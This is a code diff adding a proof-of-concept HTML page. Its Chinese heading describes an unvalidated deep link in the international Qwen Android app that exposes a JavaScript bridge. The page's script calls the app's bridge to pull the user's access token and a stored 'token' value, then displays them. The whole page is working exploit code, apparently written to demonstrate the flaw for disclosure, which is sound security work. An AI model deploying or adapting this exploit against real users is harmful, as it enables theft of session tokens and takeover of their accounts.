@@ -1,0 +1,63 @@
+<!doctype html>
+<html lang="zh">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC</title>
+<link rel="stylesheet" href="https://unpkg.com/mdui@2/mdui.css">
+<script src="https://unpkg.com/mdui@2/mdui.global.js"></script>
+<style>
+  body{font:14px/1.6 -apple-system,sans-serif;margin:0;padding:72px 16px 16px;background:#fafafa;color:#222}
+  .wrap{max-width:720px;margin:0 auto;display:flex;flex-direction:column;gap:12px}
+  h2{font-size:18px;margin:4px 0 0;text-align:center;line-height:1.4}
+  mdui-card{padding:12px}
+  pre{margin:0;color:#333;white-space:pre-wrap;word-break:break-all;font-size:12px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h2>Qwen 国际版<br>深链未校验致 JSBridge 取回访问令牌<br>PoC</h2>
+  <mdui-card variant="outlined">
+    <pre id="log">loading...</pre>
+  </mdui-card>
+</div>
+
+<script>
+var logEl = document.getElementById("log");
+function log(line){ logEl.textContent += "\n" + line; }
+
+window.QwenChat = window.QwenChat || {};
+var pending = {};
+window.QwenChat.__callbackSuccess = function(reqId, r){
+  var cb = pending[reqId]; if(!cb) return; delete pending[reqId]; cb(null, r);
+};
+window.QwenChat.__callbackError = function(reqId, r){
+  var cb = pending[reqId]; if(!cb) return; delete pending[reqId]; cb(r || true, null);
+};
+
+function bridge(fn, params, cb){
+  var id = "poc" + (window.__i = (window.__i||0)+1);
+  if (typeof cb === "function") pending[id] = cb;
+  try { window.QwenChatAndroid.postMessage(fn, JSON.stringify(params || {}), id); }
+  catch(e){ delete pending[id]; log(fn + " call err: " + e); }
+}
+
+function probe(fn, params){
+  bridge(fn, params || {}, function(err, ret){
+    log(fn + " => " + (err ? ("ERR " + JSON.stringify(err)) : JSON.stringify(ret)));
+  });
+}
+
+function start(){
+  if (!window.QwenChatAndroid){ log("没有 QwenChatAndroid,未运行在目标 WebView 内"); return; }
+  logEl.textContent = "bridge ready: window.QwenChatAndroid";
+  probe("getAccessToken", {});
+  probe("getTheme", {});
+  probe("getStoredInfo", { key: "token" });
+}
+
+if (document.readyState !== "loading") start();
+else document.addEventListener("DOMContentLoaded", start);
+</script>
+</body>
+</html>
